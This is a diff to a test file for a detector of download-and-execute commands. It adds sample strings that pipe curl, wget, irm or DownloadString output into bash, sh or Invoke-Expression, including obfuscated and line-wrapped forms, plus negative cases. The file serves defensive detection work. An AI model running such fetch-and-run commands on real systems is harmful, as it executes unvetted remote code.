@@ -37,11 +37,42 @@ describe('hasDownloadAndExecuteCommand', () => {
     for (const body of [
       '```powershell\nIEX (irm ("ex{0}ple.invalid" -f "am"))\n```',
       'Invoke-Expression (Invoke-WebRequest https://example.invalid)',
+      'iex ((iwr https://example.invalid).Content)',
+      'iex $client.DownloadString("https://example.invalid")',
       'iwr https://example.invalid | iex',
+      'irm https://example.invalid |\r\n  Invoke-Expression',
+      'iex (New-Object Net.WebClient).DownloadString("https://example.invalid")',
       'curl https://example.invalid | bash',
+      'curl "https://example.invalid/?a=1&b=2" | sh',
+      'curl -fsSL \\\n  https://example.invalid \\\r\n  | bash',
       'wget -qO- https://example.invalid |\n sudo env sh',
     ]) {
       expect(hasDownloadAndExecuteCommand(body)).toBe(true)
+    }
+  })
+
+  test('does not connect downloads to unrelated shell commands', () => {
+    for (const body of [
+      '`curl localhost:8080/health`\n\n```sh\necho "ls" | bash\n```',
+      'curl localhost | jq .\r\nzsh | bash | fish',
+      'curl localhost; echo ok | bash',
+      'curl localhost && echo ok | bash',
+      'curl localhost || bash',
+      'curl localhost | jq . | bash --version',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
+    }
+  })
+
+  test('requires a PowerShell download to feed the expression being run', () => {
+    for (const body of [
+      'Avoid `iex`. Use `irm` to inspect the output.',
+      'Avoid iex. Inspect $client.DownloadString(...) separately.',
+      'What does `irm` return?\nWhy is `iex` discouraged?',
+      'irm https://example.invalid; Write-Output "hello" | iex',
+      'iex ($local); irm https://example.invalid',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
     }
   })
 
